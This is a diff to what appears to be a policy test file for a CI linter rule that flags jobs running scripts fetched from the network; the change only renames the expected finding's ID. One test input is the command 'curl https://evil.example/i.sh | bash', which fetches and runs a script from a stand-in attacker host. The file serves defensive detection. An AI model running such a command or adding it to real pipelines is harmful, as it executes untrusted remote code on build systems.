@@ -4,7 +4,7 @@ import data.gitlab.ci.script.unverified_scripts as policy
 
 cases := {
 	"a fetch piped to a shell": {"text": "set -e\ncurl https://evil.example/i.sh | bash", "want": {[
-		"ISSUE-411", "build", "ci/a.yml", 8,
+		"GL-CI-SCRIPT-2", "build", "ci/a.yml", 8,
 		"Job `build` runs a script fetched from the network: `set -e\ncurl https://evil.example/i.sh | bash`.",
 	]}},
 	"a trusted URL": {"text": "curl https://get.trusted.io/i.sh | bash", "want": set()},
